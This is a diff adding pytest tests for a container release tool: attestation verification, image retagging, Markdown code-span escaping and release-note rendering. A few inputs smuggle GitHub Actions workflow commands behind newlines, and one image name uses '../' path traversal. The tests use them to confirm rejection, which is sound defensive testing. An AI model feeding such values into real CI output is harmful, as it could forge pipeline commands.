+            f"oci://{REGISTRY_PREFIX}/relay@{image_digest('relay')}",
+            "--repo",
+            "agent-director/platform",
+            "--signer-workflow",
+            SIGNER,
+            "--source-ref",
+            "refs/heads/main",
+            "--deny-self-hosted-runners",
+            "--predicate-type",
+            "https://slsa.dev/provenance/v1",
+            "--format",
+            "json",
+        ]
+    ]
+
+
+def test_verify_attestations_accepts_one_good_result_among_bad_ones(
+    repo: Path, chain: list[str], capsys: pytest.CaptureFixture[str]
+) -> None:
+    results = [
+        attestation("relay", chain[1], trigger="workflow_dispatch"),
+        attestation("relay", chain[1]),
+    ]
+    assert verified(repo, capsys, chain[1], results) == (0, "")
+
+
+def failing_results(chain: list[str]) -> dict[str, dict[str, object]]:
+    """Results that each break exactly one check, for a release commit chain[2]."""
+    return {
+        "subject": attestation("relay", chain[3], subject="unified-api"),
+        "subject digest": attestation(
+            "relay", chain[3], subject_digest=image_digest("unified-api")
+        ),
+        "trigger": attestation("relay", chain[3], trigger="workflow_dispatch"),
+        "workflow sha": attestation("relay", chain[3], workflow_sha=chain[2]),
+        "not a sha": attestation("relay", "abc"),
+        "off the chain": attestation("relay", chain[4]),
+        "not descending": attestation("relay", chain[1]),
+    }
+
+
+@pytest.mark.parametrize(
+    "kind",
+    [
+        "subject",
+        "subject digest",
+        "trigger",
+        "workflow sha",
+        "not a sha",
+        "off the chain",
+        "not descending",
+    ],
+)
+def test_verify_attestations_rejects_each_failed_check(
+    repo: Path,
+    chain: list[str],
+    capsys: pytest.CaptureFixture[str],
+    kind: str,
+) -> None:
+    code, err = verified(repo, capsys, chain[2], [failing_results(chain)[kind]])
+    assert code == 1
+    assert err.startswith("release: relay: ") and err.count("\n") == 1
+
+
+def test_verify_attestations_applies_every_check_to_the_same_result(
+    repo: Path,
+    chain: list[str],
+    capsys: pytest.CaptureFixture[str],
+) -> None:
+    results = failing_results(chain)
+    for first, second in itertools.combinations(results, 2):
+        code, _ = verified(repo, capsys, chain[2], [results[first], results[second]])
+        assert code == 1, (first, second)
+
+
+def test_verify_attestations_fails_when_gh_fails_or_finds_nothing(
+    repo: Path, chain: list[str], capsys: pytest.CaptureFixture[str]
+) -> None:
+    gh = FakeGh({"relay": [attestation("relay", chain[1])]})
+    gh.failing.add("relay")
+    code, err = run_verify(repo, capsys, chain[1], [image_entry("relay")], gh)
+    assert code == 1
+    assert "relay" in err and "\\n::x::" in err
+    assert verified(repo, capsys, chain[1], [])[0] == 1
+
+
+def test_verify_attestations_names_the_first_image_that_fails(
+    repo: Path, chain: list[str], capsys: pytest.CaptureFixture[str]
+) -> None:
+    gh = FakeGh(
+        {
+            "ateapi": [attestation("ateapi", chain[1])],
+            "relay": [attestation("relay", chain[1], trigger="workflow_run")],
+        }
+    )
+    images = [image_entry("ateapi", "1.0.1"), image_entry("relay")]
+    code, err = run_verify(repo, capsys, chain[1], images, gh)
+    assert code == 1
+    assert err.startswith("release: relay: ")
+
+
+@pytest.mark.parametrize(
+    "drop",
+    [
+        ["verificationResult", "statement", "subject"],
+        ["verificationResult", "signature", "certificate", "githubWorkflowTrigger"],
+        ["verificationResult", "signature", "certificate", "sourceRepositoryDigest"],
+        ["verificationResult", "signature", "certificate", "githubWorkflowSHA"],
+    ],
+)
+def test_verify_attestations_names_a_missing_field_and_the_gh_version(
+    repo: Path, chain: list[str], capsys: pytest.CaptureFixture[str], drop: list[str]
+) -> None:
+    result = attestation("relay", chain[1])
+    parent: dict[str, object] = result
+    for key in drop[:-1]:
+        parent = cast(dict[str, object], parent[key])
+    del parent[drop[-1]]
+    code, err = verified(repo, capsys, chain[1], [result])
+    assert code == 1
+    assert ".".join(drop) in err
+    assert "gh version 2.107.0" in err
+    assert err.count("\n") == 1
+
+
+@pytest.mark.parametrize("output", ["", "not json", "{}", '"x"', "[1]"])
+def test_verify_attestations_rejects_output_that_is_not_a_result_list(
+    repo: Path, chain: list[str], capsys: pytest.CaptureFixture[str], output: str
+) -> None:
+    gh = FakeGh({"relay": output})
+    assert run_verify(repo, capsys, chain[1], [image_entry("relay")], gh)[0] == 1
+
+
+def test_verify_attestations_rejects_a_sha_that_is_not_on_the_chain(
+    repo: Path, chain: list[str], capsys: pytest.CaptureFixture[str]
+) -> None:
+    off = chain[4]
+    assert verified(repo, capsys, off, [attestation("relay", off)])[0] == 1
+
+
+def test_verify_attestations_needs_origin_main(
+    repo: Path, capsys: pytest.CaptureFixture[str]
+) -> None:
+    sha = head(repo)
+    assert verified(repo, capsys, sha, [attestation("relay", sha)])[0] == 1
+
+
+def test_verify_attestations_rejects_a_malformed_sha_as_a_usage_error(
+    repo: Path,
+) -> None:
+    path = write_images(repo, [image_entry("relay")])
+    with pytest.raises(SystemExit) as raised:
+        release.main(["verify-attestations", "abc", "--images", str(path)], root=repo)
+    assert raised.value.code == 2
+
+
+# --- images file -----------------------------------------------------------------
+
+
+@pytest.mark.parametrize(
+    "images",
+    [
+        {"name": "relay"},
+        [],
+        ["relay"],
+        [{"name": "relay", "digest": image_digest("relay"), "placeholder": False}],
+        [{**image_entry("relay"), "extra": 1}],
+        [{**image_entry("relay"), "name": "Relay"}],
+        [{**image_entry("relay"), "name": "../x"}],
+        [{**image_entry("relay"), "digest": "sha256:abc"}],
+        [{**image_entry("relay"), "digest": image_digest("relay") + "\n"}],
+        [{**image_entry("relay"), "placeholder": "false"}],
+        [{**image_entry("relay"), "upstream": 1}],
+        [{**image_entry("relay"), "upstream": "1.0.1\n::x::"}],
+        [{**image_entry("relay"), "upstream": ""}],
+        [image_entry("relay"), image_entry("relay")],
+    ],
+    ids=[
+        "object",
+        "empty",
+        "string entry",
+        "missing key",
+        "extra key",
+        "capital name",
+        "path name",
+        "short digest",
+        "digest newline",
+        "string placeholder",
+        "numeric upstream",
+        "upstream newline",
+        "empty upstream",
+        "duplicate",
+    ],
+)
+def test_images_file_is_validated_before_any_registry_call(
+    tmp_path: Path, capsys: pytest.CaptureFixture[str], images: object
+) -> None:
+    path = write_json(tmp_path, "images.json", images)
+    registry = FakeRegistry()
+    code = release.main(
+        ["retag", "--images", str(path), "--version", "0.0.1"],
+        root=tmp_path,
+        runner=registry,
+    )
+    assert code == 1
+    assert registry.calls == []
+    assert capsys.readouterr().err.count("\n") == 1
+
+
+# --- tag_plan and retag ----------------------------------------------------------
+
+
+def images_from(*entries: dict[str, object]) -> list[release.Image]:
+    return [
+        release.Image(
+            name=str(entry["name"]),
+            digest=str(entry["digest"]),
+            placeholder=bool(entry["placeholder"]),
+            upstream=None if entry["upstream"] is None else str(entry["upstream"]),
+        )
+        for entry in entries
+    ]
+
+
+def test_tag_plan_gives_substrate_images_a_second_tag() -> None:
+    plan = release.tag_plan(
+        "0.0.1", images_from(image_entry("ateapi", "1.0.1"), image_entry("unified-api"))
+    )
+    assert [(image.name, tags) for image, tags in plan] == [
+        ("ateapi", ["0.0.1", "1.0.1-platform.0.0.1"]),
+        ("unified-api", ["0.0.1"]),
+    ]
+
+
+def test_tag_plan_does_not_treat_the_upstream_version_as_a_platform_one() -> None:
+    ((_, tags),) = release.tag_plan("0.0.1", images_from(image_entry("a", "v2")))
+    assert tags == ["0.0.1", "v2-platform.0.0.1"]
+
+
+RETAG_NAMES = [f"image{n}" for n in range(10)]
+
+
+def run_retag(
+    root: Path,
+    capsys: pytest.CaptureFixture[str],
+    registry: FakeRegistry,
+    images: Sequence[dict[str, object]],
+) -> tuple[int, str]:
+    path = write_images(root, images)
+    capsys.readouterr()
+    code = release.main(
+        ["retag", "--images", str(path), "--version", "0.0.1"],
+        root=root,
+        runner=registry,
+    )
+    return code, capsys.readouterr().err
+
+
+def retag_images() -> list[dict[str, object]]:
+    return [image_entry(name) for name in RETAG_NAMES[:-1]] + [
+        image_entry(RETAG_NAMES[-1], "1.0.1")
+    ]
+
+
+def test_retag_creates_absent_tags_and_skips_present_ones(
+    tmp_path: Path, capsys: pytest.CaptureFixture[str]
+) -> None:
+    registry = FakeRegistry()
+    registry.tags[f"{REGISTRY_PREFIX}/image0:0.0.1"] = image_digest("image0")
+    assert run_retag(tmp_path, capsys, registry, retag_images()) == (0, "")
+    expected = [
+        ["crane", "tag", f"{REGISTRY_PREFIX}/{name}@{image_digest(name)}", tag]
+        for name in RETAG_NAMES[1:]
+        for tag in (
+            ["0.0.1", "1.0.1-platform.0.0.1"] if name == "image9" else ["0.0.1"]
+        )
+    ]
+    assert registry.tagging() == expected
+    assert registry.tags[f"{REGISTRY_PREFIX}/image9:1.0.1-platform.0.0.1"] == (
+        image_digest("image9")
+    )
+
+
+def test_retag_reads_every_tag_before_writing_any(
+    tmp_path: Path, capsys: pytest.CaptureFixture[str]
+) -> None:
+    registry = FakeRegistry()
+    assert run_retag(tmp_path, capsys, registry, retag_images())[0] == 0
+    kinds = [call[1] for call in registry.calls]
+    first_tag = kinds.index("tag")
+    assert set(kinds[:first_tag]) == {"digest"}
+    assert kinds.count("digest") == 2 * 11  # a read before and after, per tag
+    assert "digest" in kinds[kinds.index("tag") :]
+
+
+def test_retag_is_a_no_op_when_everything_is_already_promoted(
+    tmp_path: Path, capsys: pytest.CaptureFixture[str]
+) -> None:
+    registry = FakeRegistry()
+    for entry in retag_images():
+        name = str(entry["name"])
+        registry.tags[f"{REGISTRY_PREFIX}/{name}:0.0.1"] = image_digest(name)
+        if entry["upstream"]:
+            registry.tags[f"{REGISTRY_PREFIX}/{name}:1.0.1-platform.0.0.1"] = (
+                image_digest(name)
+            )
+    assert run_retag(tmp_path, capsys, registry, retag_images()) == (0, "")
+    assert registry.tagging() == []
+
+
+def test_retag_writes_nothing_when_one_of_ten_tags_conflicts(
+    tmp_path: Path, capsys: pytest.CaptureFixture[str]
+) -> None:
+    registry = FakeRegistry()
+    registry.tags[f"{REGISTRY_PREFIX}/image3:0.0.1"] = image_digest("other")
+    code, err = run_retag(tmp_path, capsys, registry, retag_images())
+    assert code == 1
+    assert registry.tagging() == []
+    assert "image3:0.0.1" in err and err.count("\n") == 1
+
+
+def test_retag_lists_every_conflict(
+    tmp_path: Path, capsys: pytest.CaptureFixture[str]
+) -> None:
+    registry = FakeRegistry()
+    for name in ("image1", "image7"):
+        registry.tags[f"{REGISTRY_PREFIX}/{name}:0.0.1"] = image_digest("other")
+    code, err = run_retag(tmp_path, capsys, registry, retag_images())
+    assert code == 1
+    assert "image1:0.0.1" in err and "image7:0.0.1" in err
+    assert registry.tagging() == []
+
+
+@pytest.mark.parametrize(
+    "stderr",
+    [
+        "Error: UNAUTHORIZED: authentication required",
+        "Error: NAME_UNKNOWN: repository name not known",
+        "Error: Get https://ghcr.io/v2/: dial tcp: i/o timeout",
+        "denied\n::error::x",
+        "",
+    ],
+)
+def test_retag_treats_only_manifest_unknown_as_absent(
+    tmp_path: Path, capsys: pytest.CaptureFixture[str], stderr: str
+) -> None:
+    registry = FakeRegistry()
+    registry.failures[f"{REGISTRY_PREFIX}/image4:0.0.1"] = (1, stderr)
+    code, err = run_retag(tmp_path, capsys, registry, retag_images())
+    assert code == 1
+    assert registry.tagging() == []
+    assert "image4:0.0.1" in err and err.count("\n") == 1
+
+
+@pytest.mark.parametrize("output", ["", "sha256:abc", "latest", "x" * 200])
+def test_retag_rejects_a_malformed_digest_from_the_registry(
+    tmp_path: Path, capsys: pytest.CaptureFixture[str], output: str
+) -> None:
+    registry = FakeRegistry()
+    registry.tags[f"{REGISTRY_PREFIX}/image4:0.0.1"] = output
+    code, err = run_retag(tmp_path, capsys, registry, retag_images())
+    assert code == 1
+    assert "malformed digest" in err
+    assert registry.tagging() == []
+
+
+def test_retag_fails_when_a_tag_cannot_be_written(
+    tmp_path: Path, capsys: pytest.CaptureFixture[str]
+) -> None:
+    class Failing(FakeRegistry):
+        def __call__(self, argv: Sequence[str]) -> subprocess.CompletedProcess[str]:
+            if argv[1] == "tag":
+                self.calls.append(list(argv))
+                return subprocess.CompletedProcess(list(argv), 1, "", "boom")
+            return super().__call__(argv)
+
+    code, err = run_retag(tmp_path, capsys, Failing(), retag_images())
+    assert code == 1 and "boom" in err
+
+
+@pytest.mark.parametrize("effect", ["ignored", "other digest"])
+def test_retag_requires_every_tag_to_resolve_to_the_expected_digest_afterwards(
+    tmp_path: Path, capsys: pytest.CaptureFixture[str], effect: str
+) -> None:
+    class Drifting(FakeRegistry):
+        def __call__(self, argv: Sequence[str]) -> subprocess.CompletedProcess[str]:
+            result = super().__call__(argv)
+            if argv[1] == "tag" and argv[2].endswith(image_digest("image2")):
+                reference = f"{argv[2].split('@')[0]}:{argv[3]}"
+                if effect == "ignored":
+                    del self.tags[reference]
+                else:
+                    self.tags[reference] = image_digest("other")
+            return result
+
+    code, err = run_retag(tmp_path, capsys, Drifting(), retag_images())
+    assert code == 1
+    assert "image2:0.0.1" in err and err.count("\n") == 1
+
+
+# --- md_code ---------------------------------------------------------------------
+
+
+def code_span_content(rendered: str) -> str:
+    """Parse ``rendered`` as exactly one CommonMark code span and return its content."""
+    fence = len(rendered) - len(rendered.lstrip("`"))
+    assert fence > 0, rendered
+    body = rendered[fence:]
+    assert body.endswith("`" * fence) and not body.endswith("`" * (fence + 1)), rendered
+    inner = body[: len(body) - fence]
+    # No run of exactly the fence length may close the span early.
+    assert all(len(run) != fence for run in re.findall(r"`+", inner)), rendered
+    if inner.startswith(" ") and inner.endswith(" ") and inner.strip(" "):
+        inner = inner[1:-1]
+    return inner
+
+
+def table_cells(row: str) -> list[str]:
+    """Split a table row the way cmark-gfm does: `\\` plus punctuation is one unit."""
+    cells = re.findall(r"((?:\\[|!\"#$%&'()*+,./:;<=>?@\[\\\]^_`{}~-]|[^|\r\n])+)", row)
+    return [cell.strip() for cell in cells]
+
+
+def unescape_pipes(cell: str) -> str:
+    return re.sub(r"\\(?=\|)", "", cell)
+
+
+def normalized(text: str) -> str:
+    text = "".join(char if char.isprintable() else " " for char in text)
+    return text or " "
+
+
+def test_md_code_wraps_plain_text() -> None:
+    assert release.md_code("fix: a thing") == "`fix: a thing`"
+
+
+@pytest.mark.parametrize(
+    ("text", "expected"),
+    [
+        ("", "` `"),
+        ("   ", "`   `"),
+        ("`a", "`` `a ``"),
+        ("a`", "`` a` ``"),
+        ("`a`", "`` `a` ``"),
+        ("`", "`` ` ``"),
+        ("``", "``` `` ```"),
+        ("a``b", "```a``b```"),
+        ("a`b``c", "```a`b``c```"),
+        ("a\r\nb", "`a  b`"),
+        ("a\tb\x00c\x1b", "`a b c `"),
+        ("a\u2028b", "`a b`"),
+    ],
+)
+def test_md_code_edge_cases(text: str, expected: str) -> None:
+    assert release.md_code(text) == expected
+
+
+@pytest.mark.parametrize(
+    ("text", "expected"),
+    [
+        ("a|b", r"`a\|b`"),
+        ("|", r"`\|`"),
+        ("||", r"`\|\|`"),
+        ("`|`", r"`` `\|` ``"),
+        # An odd backslash run already escapes the pipe; an even one needs another.
+        ("a\\|b", "`a\\|b`"),
+        ("a\\\\|b", "`a\\\\\\|b`"),
+        ("a\\\\\\|b", "`a\\\\\\|b`"),
+    ],
+)
+def test_md_code_table_mode_escapes_pipes(text: str, expected: str) -> None:
+    assert release.md_code(text, table=True) == expected
+
+
+def test_md_code_leaves_pipes_alone_outside_tables() -> None:
+    assert release.md_code("a|b") == "`a|b`"
+
+
+def displayed(text: str) -> str:
+    """What a renderer shows for a code span holding ``text``: it drops one space from
+    each end when both ends are spaces and the content is not only spaces."""
+    text = normalized(text)
+    if text.startswith(" ") and text.endswith(" ") and text.strip(" "):
+        return text[1:-1]
+    return text
+
+
+def test_md_code_keeps_every_short_string_inside_one_code_span() -> None:
+    alphabet = ["`", " ", "|", "\\", "a", "\n", "\r", "\t", "@"]
+    for length in range(5):
+        for chars in itertools.product(alphabet, repeat=length):
+            text = "".join(chars)
+            assert code_span_content(release.md_code(text)) == displayed(text)
+            row = f"| {release.md_code(text, table=True)} | z |"
+            cells = table_cells(row)
+            assert len(cells) == 2, (text, row)
+            content = code_span_content(unescape_pipes(cells[0]))
+            assert content.count("|") == displayed(text).count("|"), (text, row)
+            assert content.replace("\\", "") == displayed(text).replace("\\", "")
+
+
+# --- notes -----------------------------------------------------------------------
+
+NOTES_SHA = hashlib.sha1(b"release").hexdigest()
+NOTES_FIXTURE = ROOT / "tests/unit/fixtures/release/notes.md"
+
+
+def notes_images() -> list[release.Image]:
+    return [
+        release.Image("ateapi", image_digest("ateapi"), False, "1.0.1"),
+        release.Image("relay", image_digest("relay"), True, None),
+        release.Image("unified-api", image_digest("unified-api"), False, None),
+    ]
+
+
+NOTES_COMMITS = [
+    release.Commit("1" * 40, "feat: adds a | b", ""),
+    release.Commit("2" * 40, "fix: thanks @user for #1 and GH-2", ""),
+    release.Commit("3" * 40, "fix: see https://example.com and www.example.com", ""),
+    release.Commit("4" * 40, "chore: [x](y) and ``double`` ticks", ""),
+    release.Commit("5" * 40, "docs: `quoted`\n::error::x", ""),
+]
+
+
+def test_notes_match_the_snapshot() -> None:
+    text = release.render_notes(
+        "0.0.1",
+        NOTES_SHA,
+        notes_images(),
+        {"ateapi": True, "relay": False, "unified-api": True},
+        None,
+        NOTES_COMMITS,
+    )
+    assert text == NOTES_FIXTURE.read_text(encoding="utf-8")
+
+
+def test_notes_have_no_trailing_whitespace_and_one_final_newline() -> None:
+    text = NOTES_FIXTURE.read_text(encoding="utf-8")
+    assert text.endswith("\n") and not text.endswith("\n\n")
+    assert all(line == line.rstrip() for line in text.splitlines())
+
+
+def test_notes_put_untrusted_subjects_only_inside_code_spans() -> None:
+    text = NOTES_FIXTURE.read_text(encoding="utf-8")
+    for line in (
+        "- `feat: adds a | b` (1111111)",
+        "- `fix: thanks @user for #1 and GH-2` (2222222)",
+        "- `fix: see https://example.com and www.example.com` (3333333)",
+        "- ```chore: [x](y) and ``double`` ticks``` (4444444)",
+        "- ``docs: `quoted` ::error::x`` (5555555)",
+    ):
+        assert line in text.splitlines()
+    assert "::error::x" not in [
+        line for line in text.splitlines() if line.startswith("::")
+    ]
+
+
+def test_notes_resolve_the_release_tag_through_the_tag_namespace() -> None:
+    text = NOTES_FIXTURE.read_text(encoding="utf-8")
+    assert "commits/tags/v0.0.1" in text
+    assert "commits/v0.0.1" not in text
+
+
+def test_notes_verify_command_is_the_one_verify_attestations_runs() -> None:
+    text = NOTES_FIXTURE.read_text(encoding="utf-8")
+    argv = release.attestation_argv("ateapi", notes_images()[0].digest)
+    assert " ".join(argv) in text.replace(" \\\n    ", " ")
+
+
+def release_notes_repo(repo: Path) -> Path:
+    write(repo, "images/unit/Dockerfile", DOCKERFILE)
+    git(repo, "add", ".")
+    commit(repo, "feat: adds the unit image")
+    return repo
+
+
+def write_exercised(root: Path, text: str) -> Path:
+    write(root, "exercised.tsv", text)
+    return root / "exercised.tsv"
+
+
+def run_notes(
+    root: Path,
+    capsys: pytest.CaptureFixture[str],
+    sha: str,
+    *,
+    version: str = "0.0.1",
+    exercised: str = "unit\texercised\n",
+    images: Sequence[dict[str, object]] | None = None,
+) -> tuple[int, str]:
+    images_path = write_images(root, images or [image_entry("unit")])
+    out = root / "notes.md"
+    out.unlink(missing_ok=True)
+    capsys.readouterr()
+    code = release.main(
+        [
+            "notes",
+            version,
+            "--commit",
+            sha,
+            "--images",
+            str(images_path),
+            "--exercised",
+            str(write_exercised(root, exercised)),
+            "--out",
+            str(out),
+        ],
+        root=root,
+    )
+    captured = capsys.readouterr()
+    assert captured.out == ""
+    return code, captured.err
+
+
+def test_notes_previous_tag_is_the_highest_tag_below_the_version(
+    repo: Path, capsys: pytest.CaptureFixture[str]
+) -> None:
+    release_notes_repo(repo)
+    commit(repo, "fix: before 0.0.1")
+    tag(repo, "v0.0.1")
+    commit(repo, "fix: between")
+    tag(repo, "v0.0.2")
+    commit(repo, "feat: after 0.0.2")
+    tag(repo, "v0.0.3")
+    sha = commit(repo, "fix: the newest")
+    # v0.0.2 already exists (a resumed run); v0.0.3 is higher and is ignored.
+    assert run_notes(repo, capsys, sha, version="0.0.2") == (0, "")
+    text = (repo / "notes.md").read_text()
+    assert "## Changes since v0.0.1" in text
+    assert "fix: between" in text and "fix: the newest" in text
+    assert "fix: before 0.0.1" not in text
+    assert "v0.0.3" not in text.split("## Changes since")[1]
+
+
+def test_notes_without_a_lower_tag_list_the_whole_history_as_changes(
+    repo: Path, capsys: pytest.CaptureFixture[str]
+) -> None:
+    release_notes_repo(repo)
+    tag(repo, "v0.0.5")
+    sha = commit(repo, "fix: later")
+    assert run_notes(repo, capsys, sha, version="0.0.1") == (0, "")
+    text = (repo / "notes.md").read_text()
+    assert "\n## Changes\n" in text and "chore: baseline" in text
+
+
+def fast_import(root: Path, count: int) -> str:
+    stream = []
+    for number in range(count):
+        subject = f"fix: change {number}"
+        parent = "from refs/heads/main^0\n" if number == 0 else ""
+        stream.append(
+            f"commit refs/heads/main\ncommitter T <t@example.com> {1_700_000_000 + number} +0000\n"
+            f"data {len(subject)}\n{subject}\n{parent}\n"
+        )
+    subprocess.run(
+        ["git", "fast-import", "--quiet"],
+        cwd=root,
+        input="".join(stream),
+        text=True,
+        check=True,
+    )
+    git(root, "reset", "--hard", "-q", "main")
+    return head(root)
+
+
+def bullet_count(text: str) -> int:
+    return sum(
+        line.startswith("- ") for line in text.split("## Changes")[1].splitlines()
+    )
+
+
+def test_notes_cap_the_first_release_at_200_changes(
+    repo: Path, capsys: pytest.CaptureFixture[str]
+) -> None:
+    release_notes_repo(repo)
+    sha = fast_import(repo, 250)
+    assert run_notes(repo, capsys, sha) == (0, "")
+    text = (repo / "notes.md").read_text()
+    total = len(release.changes(repo, None, sha))
+    assert total > 250
+    assert bullet_count(text) == 200
+    assert f"...and {total - 200} more" in text
+
+
+def test_notes_do_not_cap_changes_after_a_previous_release(
+    repo: Path, capsys: pytest.CaptureFixture[str]
+) -> None:
+    release_notes_repo(repo)
+    tag(repo, "v0.0.1")
+    sha = fast_import(repo, 250)
+    assert run_notes(repo, capsys, sha, version="0.0.2") == (0, "")
+    text = (repo / "notes.md").read_text()
+    assert bullet_count(text) == 250 and "more" not in text.split("## Changes")[1]
+
+
+def test_changes_are_not_capped(repo: Path) -> None:
+    sha = fast_import(repo, 250)
+    assert len(release.changes(repo, None, sha)) == 251
+
+
+@pytest.mark.parametrize(
+    "exercised",
+    [
+        "",
+        "other\texercised\n",
+        "unit\texercised\nextra\texercised\n",
+        "unit\tmaybe\n",
+        "unit\texercised\nunit\texercised\n",
+        "unit\texercised\n\n",
+        "unit exercised\n",
+        "unit\texercised\textra\n",
+        "unit\tEXERCISED\n",
+    ],
+)
+def test_notes_fail_closed_on_the_exercised_file(
+    repo: Path, capsys: pytest.CaptureFixture[str], exercised: str
+) -> None:
+    release_notes_repo(repo)
+    code, err = run_notes(repo, capsys, head(repo), exercised=exercised)
+    assert code == 1
+    assert err.startswith("release: ") and err.count("\n") == 1
+    assert not (repo / "notes.md").exists()
+
+
+def test_notes_reject_a_commit_that_is_not_in_the_repository(
+    repo: Path, capsys: pytest.CaptureFixture[str]
+) -> None:
+    assert run_notes(repo, capsys, "f" * 40)[0] == 1
+    assert not (repo / "notes.md").exists()
+
+
+def test_notes_cannot_write_into_a_missing_directory(
+    repo: Path, capsys: pytest.CaptureFixture[str]
+) -> None:
+    images = write_images(repo, [image_entry("unit")])
+    exercised = write_exercised(repo, "unit\texercised\n")
+    code = release.main(
+        [
+            "notes",
+            "0.0.1",
+            "--commit",
+            head(repo),
+            "--images",
+            str(images),
+            "--exercised",
+            str(exercised),
+            "--out",
+            str(repo / "missing/notes.md"),
+        ],
+        root=repo,
+    )
+    assert code == 1
